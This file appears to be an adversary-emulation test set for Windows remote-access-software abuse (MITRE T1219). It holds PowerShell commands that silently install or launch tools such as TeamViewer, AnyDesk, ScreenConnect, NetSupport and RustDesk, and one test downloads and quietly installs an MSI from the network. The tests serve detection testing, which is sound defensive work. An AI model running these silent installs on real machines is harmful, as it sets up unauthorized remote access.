@@ -1,0 +1,305 @@
+technique_id: T1219
+name: Remote Access Software
+platform: windows
+tests:
+- name: TeamViewer Files Detected Test on Windows
+  description: An adversary may attempt to trick the user into downloading teamviewer
+    and using this to maintain access to the machine. Download of TeamViewer installer
+    will be at the destination location when sucessfully executed.
+  command: 'Start-Process -Wait "#{installer_path}" /S;
+
+    Start-Process ''C:\Program Files\TeamViewer\TeamViewer.exe''
+
+    '
+  cleanup: '$file = ''C:\Program Files\TeamViewer\uninstall.exe''
+
+    if(Test-Path $file){ Start-Process $file "/S" -ErrorAction Ignore | Out-Null }
+
+    Remove-Item "#{installer_path}" -ErrorAction Ignore | Out-Null
+
+
+    Get-ChildItem "C:\Users\*\AppData\Local" "TeamViewer" -Recurse -Force -ErrorAction
+    SilentlyContinue | ForEach-Object {
+
+    $Directory = $_.ToString()
+
+    Remove-Item $Directory -Recurse -Force -ErrorAction SilentlyContinue
+
+    }'
+  input_arguments:
+    installer_path:
+      description: where the installer will be downloaded to or already is located
+      type: path
+      default: PathToAtomicsFolder\..\ExternalPayloads\TeamViewer_Setup_x64.exe
+    download_url:
+      description: url to download teamviewer from
+      type: url
+      default: https://download.teamviewer.com/download/TeamViewer_Setup_x64.exe
+- name: AnyDesk Files Detected Test on Windows
+  description: An adversary may attempt to trick the user into downloading AnyDesk
+    and use to establish C2. Download of AnyDesk installer will be at the destination
+    location and ran when sucessfully executed.
+  command: 'Start-Process "#{installer_path}" /S;
+
+    '
+  cleanup: 'Stop-Process -Name "AnyDesk" -Force
+
+    Start-Sleep -Seconds 5
+
+    Remove-Item "#{installer_path}" -ErrorAction Ignore'
+  input_arguments:
+    installer_path:
+      description: where the AnyDesk will be downloaded to or already is located
+      type: path
+      default: PathToAtomicsFolder\..\ExternalPayloads\AnyDesk.exe
+    download_url:
+      description: url to download AnyDesk from
+      type: url
+      default: https://download.anydesk.com/AnyDesk.exe
+- name: LogMeIn Files Detected Test on Windows
+  description: An adversary may attempt to trick the user into downloading LogMeIn
+    and use to establish C2. Download of LogMeIn installer will be at the destination
+    location and ran when sucessfully executed.
+  command: 'Start-Process -Wait "#{installer_path}" /quiet;
+
+    Start-Process ''C:\Program Files (x86)\LogMeIn Ignition\LMIIgnition.exe'' "/S"
+
+    '
+  cleanup: "get-package *'LogMeIn Client'* -ErrorAction Ignore | uninstall-package\
+    \ \nRemove-Item \"#{installer_path}\" -ErrorAction Ignore\nStop-Process -Name\
+    \ \"msedge\" -Force -ErrorAction Ignore\n\nGet-ChildItem \"C:\\Users\\*\\AppData\\\
+    Local\" \"LogMeIn\" -Recurse -Force -ErrorAction SilentlyContinue | ForEach-Object\
+    \ {\n$Directory = $_.ToString()\nRemove-Item $Directory -Recurse -Force -ErrorAction\
+    \ SilentlyContinue\n}\nRemove-Item \"C:\\ProgramData\\LogMeIn\" -Recurse -Force\
+    \ -ErrorAction SilentlyContinue"
+  input_arguments:
+    installer_path:
+      description: where the installer will be downloaded to or already is located
+      type: path
+      default: PathToAtomicsFolder\..\ExternalPayloads\LogMeInIgnition.msi
+    download_url:
+      description: url to download LogMeIn from
+      type: url
+      default: https://secure.logmein.com/LogMeInIgnition.msi
+- name: GoToAssist Files Detected Test on Windows
+  description: An adversary may attempt to trick the user into downloading GoToAssist
+    and use to establish C2. Download of GoToAssist installer will be at the destination
+    location and ran when sucessfully executed.
+  command: 'Start-Process "#{installer_path}" /S;
+
+    '
+  cleanup: "Stop-Process -Name \"g2ax*\" -force\n$InstalledApp = \"GoTo Opener\"\n\
+    $Keys = Get-ChildItem -Path HKLM:\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\\
+    Uninstall, HKLM:\\SOFTWARE\\Wow6432Node\\Microsoft\\Windows\\CurrentVersion\\\
+    Uninstall -ErrorAction SilentlyContinue\n$Items = $Keys | Get-ItemProperty | where-object\
+    \ {$_.DisplayName -eq $InstalledApp}\nIf ($Items) {\n    $KeyToDelete = $Items.PSPath\n\
+    \    Remove-Item $KeyToDelete -Recurse -Force -ErrorAction SilentlyContinue\n\
+    }\n\nRemove-Item -Path \"HKCU:\\Software\\LogMeInInc\\GoTo*\" -Recurse -Force\
+    \ -ErrorAction SilentlyContinue\nRemove-Item -Path \"HKCU:\\Software\\Microsoft\\\
+    Installer\\Products\\0DFBD403713E24D4FA13BECFB6B96E3E\" -Recurse -Force -ErrorAction\
+    \ SilentlyContinue\nGet-ChildItem \"C:\\Users\\*\\AppData\\Local\" \"GoTo Opener\"\
+    \ -Recurse -Force -ErrorAction SilentlyContinue | ForEach-Object {\n$Directory\
+    \ = $_.ToString()\nRemove-Item $Directory -Recurse -Force -ErrorAction SilentlyContinue\n\
+    }\nGet-ChildItem \"C:\\Users\\*\\AppData\\Local\" \"GoToAssist Remote Support\
+    \ Expert\" -Recurse -Force -ErrorAction SilentlyContinue | ForEach-Object {\n\
+    $Directory = $_.ToString()\nRemove-Item $Directory -Recurse -Force -ErrorAction\
+    \ SilentlyContinue\n}\nStart-Process -FilePath \"C:\\Program Files (x86)\\GoToAssist\
+    \ Remote Support Expert\\1702\\g2ax_uninstaller_expert.exe\" -ArgumentList \"\
+    /uninstall /silent\" -Wait -PassThru | Out-Null\n"
+  input_arguments:
+    installer_path:
+      description: where GoToAssist will be downloaded to or already is located
+      type: path
+      default: PathToAtomicsFolder\..\ExternalPayloads\GoToAssist.exe
+    download_url:
+      description: url to download GoToAssist from
+      type: url
+      default: https://launch.getgo.com/launcher2/helper?token=e0-FaCddxmtMoX8_cY4czssnTeGvy83ihp8CLREfvwQshiBW0_RcbdoaEp8IA-Qn8wpbKlpGIflS-39gW6RuWRM-XHwtkRVMLBsp5RSKp-a3PBM-Pb1Fliy73EDgoaxr-q83WtXbLKqD7-u3cfDl9gKsymmhdkTGsXcDXir90NqKj92LsN_KpyYwV06lIxsdRekhNZjNwhkWrBa_hG8RQJqWSGk6tkZLVMuMufmn37eC2Cqqiwq5bCGnH5dYiSUUsklSedRLjh4N46qPYT1bAU0qD25ZPr-Kvf4Kzu9bT02q3Yntj02ZA99TxL2-SKzgryizoopBPg4Ilfo5t78UxKTYeEwo4etQECfkCRvenkTRlIHmowdbd88zz7NiccXnbHJZehgs6_-JSVjQIdPTXZbF9T5z44mi4BQYMtZAS3DE86F0C3D4Tcd7fa5F6Ve8rQWt7pvqFCYyiJAailslxOw0LsGyFokoy65tMF980ReP8zhVcTKYP8s8mhGXihUQJQPNk20Sw"&"downloadTrigger=restart"&"renameFile=1
+- name: ScreenConnect Application Download and Install on Windows
+  description: 'An adversary may attempt to trick the user into downloading ScreenConnect
+    for use as a C2 channel. Download of ScreenConnect installer will be in the Downloads
+    directory.
+
+    Msiexec will be used to quietly insall ScreenConnect.'
+  command: '$installer = "C:\Users\$env:username\Downloads\ScreenConnect.msi"
+
+    Invoke-WebRequest -OutFile $installer "https://d1kuyuqowve5id.cloudfront.net/ScreenConnect_25.1.10.9197_Release.msi"
+
+    msiexec /i $installer /qn
+
+    '
+  cleanup: '$installer = "C:\Users\$env:username\Downloads\ScreenConnect.msi"
+
+    msiexec /x $installer /qn
+
+    '
+  input_arguments: {}
+- name: Ammyy Admin Software Execution
+  description: "An adversary may attempt to trick the user into downloading Ammyy\
+    \ Admin Remote Desktop Software for use as a C2 channel. \nUpon successful execution,\
+    \ Ammyy Admin will be executed."
+  command: 'Start-Process "#{Ammyy_Admin_Path}"
+
+    '
+  cleanup: 'Stop-Process -Name "Ammyy" -force -erroraction silentlycontinue
+
+    '
+  input_arguments:
+    Ammyy_Admin_Path:
+      description: Path of Ammyy Admin executable
+      type: path
+      default: PathToAtomicsFolder\..\ExternalPayloads\ammyy.exe
+- name: RemotePC Software Execution
+  description: "An adversary may attempt to trick the user into downloading RemotePC\
+    \ Software for use as a C2 channel. \nUpon successful execution, RemotePC will\
+    \ be executed."
+  command: 'Start-Process "#{RemotePC_Path}"
+
+    '
+  cleanup: "Unregister-ScheduledTask -TaskName \"RemotePC\" -Confirm:$False -ErrorAction\
+    \ SilentlyContinue\nUnregister-ScheduledTask -TaskName \"RPCServiceHealthCheck\"\
+    \ -Confirm:$False -ErrorAction SilentlyContinue\nUnregister-ScheduledTask -TaskName\
+    \ \"ServiceMonitor\" -Confirm:$False -ErrorAction SilentlyContinue\nUnregister-ScheduledTask\
+    \ -TaskName \"StartRPCService\" -Confirm:$False -ErrorAction SilentlyContinue\
+    \      \nStop-Process -Name \"RemotePCPerformance\" -force -erroraction silentlycontinue\n\
+    Stop-Process -Name \"RPCPerformanceService\" -force -erroraction silentlycontinue\n\
+    Stop-Process -Name \"RemotePCUIU\" -force -erroraction silentlycontinue\nStop-Process\
+    \ -Name \"RPCDownloader\" -force -erroraction silentlycontinue\nStop-Process -Name\
+    \ \"RemotePCService\" -force -erroraction silentlycontinue\nStop-Process -Name\
+    \ \"RPCService\" -force -erroraction silentlycontinue\n"
+  input_arguments:
+    RemotePC_Path:
+      description: Path of RemotePC executable
+      type: path
+      default: PathToAtomicsFolder\..\ExternalPayloads\RemotePC.exe
+- name: NetSupport - RAT Execution
+  description: A recent trend by threat actors, once a foothold is established, maintain
+    long term persistence using third party remote services such as NetSupport to
+    provide the operator with access to the network using legitimate services.
+  command: 'Start-Process "#{NetSupport_Path}" -ArgumentList "/S /v/qn"
+
+    '
+  cleanup: 'Stop-Process -Name "client32" -force -erroraction silentlycontinue
+
+    '
+  input_arguments:
+    NetSupport_Path:
+      description: Path to the NetSupport executable.
+      type: path
+      default: PathToAtomicsFolder\..\ExternalPayloads\T1219_NetSupport.exe
+- name: UltraViewer - RAT Execution
+  description: A recent trend by threat actors, once a foothold is established, maintain
+    long term persistence using third party remote services such as UltraViewer to
+    provide the operator with access to the network using legitimate services.
+  command: 'Start-Process -Wait -FilePath "#{UltraViewer_Path}" -Argument "/silent"
+    -PassThru
+
+    Start-Process ''C:\Program Files (x86)\UltraViewer\UltraViewer_Desktop.exe''
+
+    '
+  cleanup: 'Stop-Process -Name "UltraViewer_Desktop" -Force -ErrorAction SilentlyContinue
+
+    '
+  input_arguments:
+    UltraViewer_Path:
+      description: Path to the UltraViewer executable.
+      type: path
+      default: PathToAtomicsFolder\..\ExternalPayloads\T1219_UltraViewer.exe
+- name: UltraVNC Execution
+  description: 'An adversary may attempt to trick the user into downloading UltraVNC
+    for use as a C2 channel.
+
+    Upon successful execution, UltraVNC will be executed.'
+  command: 'Start-Process #{UltraVNC_Viewer_Path}
+
+    '
+  cleanup: 'Stop-Process -Name "vncviewer" -force -erroraction silentlycontinue
+
+    '
+  input_arguments:
+    UltraVNC_Viewer_Path:
+      description: Path of UltraVNC Viewer executable
+      type: path
+      default: $env:ProgramFiles\'uvnc bvba\UltraVnc\vncviewer.exe'
+- name: MSP360 Connect Execution
+  description: 'An adversary may attempt to trick the user into downloading MSP360
+    Connect for use as a C2 channel.
+
+    Upon successful execution, MSP360 Connect will be executed.'
+  command: 'Start-Process #{MSP360_Connect_Path}
+
+    '
+  cleanup: 'Stop-Process -Name "Connect" -force -erroraction silentlycontinue
+
+    '
+  input_arguments:
+    MSP360_Connect_Path:
+      description: Path of MSP360 executable
+      type: path
+      default: $env:ProgramFiles\Connect\Connect.exe
+    MSP360_Download_Url:
+      description: URL to download MSP360 Connect from
+      type: url
+      default: null
+- name: RustDesk Files Detected Test on Windows
+  description: "An adversary may attempt to trick the user into downloading RustDesk\
+    \ and use this to maintain access to the machine. \nDownload of RustDesk installer\
+    \ will be at the destination location when successfully executed."
+  command: Start-Process "#{installer_path}" /S;
+  cleanup: 'Stop-Process -Name "rustdesk" -Force
+
+    Remove-Item "#{installer_path}" -ErrorAction Ignore
+
+    Get-ChildItem "C:\Users\*\AppData\Local" "rustdesk" -Recurse -Force -ErrorAction
+    SilentlyContinue | ForEach-Object {
+
+    $Directory = $_.ToString()
+
+    Remove-Item $Directory -Recurse -Force -ErrorAction SilentlyContinue
+
+    }
+
+
+    Remove-Item "C:\ProgramData\RustDesk" -Recurse -Force -ErrorAction SilentlyContinue'
+  input_arguments:
+    installer_path:
+      description: where the installer will be downloaded to or already is located
+      type: path
+      default: PathToAtomicsFolder\..\ExternalPayloads\rustdesk-1.2.3-1-x86_64.exe
+    download_url:
+      description: url to download teamviewer from
+      type: url
+      default: https://github.com/rustdesk/rustdesk/releases/download/1.2.3-1/rustdesk-1.2.3-1-x86_64.exe
+- name: Splashtop Execution
+  description: 'An adversary may attempt to trick the user into downloading Splashtop
+    for use as a C2 channel.
+
+    Upon successful execution, Splashtop will be executed.'
+  command: 'Start-Process "#{Splashtop_Path}"
+
+    '
+  cleanup: 'Stop-Process -Name "strwinclt" -force -erroraction silentlycontinue
+
+    '
+  input_arguments:
+    Splashtop_Path:
+      description: Path of Splashtop executable
+      type: path
+      default: ${env:programfiles(x86)}\Splashtop\Splashtop Remote\Client for STP\strwinclt.exe
+- name: Splashtop Streamer Execution
+  description: An adversary may attempt to use Splashtop Streamer to gain unattended
+    remote interactive access. Upon successful execution, Splashtop streamer will
+    be executed.
+  command: Start-Process -FilePath "C:Program Files (x86)\Splashtop\Splashtop Remote\Server\#{srserver_exe}"
+  cleanup: ''
+  input_arguments:
+    srserver_exe:
+      description: Splashtop streamer installation executables
+      type: string
+      default: SRServer.exe
+- name: Microsoft App Quick Assist Execution
+  description: An adversary may attempt to trick a user into executing Microsoft Quick
+    Assist Microsoft Store app and connect to the user's machine.
+  command: Start-Process "shell:AppsFolder\MicrosoftCorporationII.QuickAssist_8wekyb3d8bbwe!App"
+  cleanup: Stop-Process -Name quickassist
+  input_arguments: {}
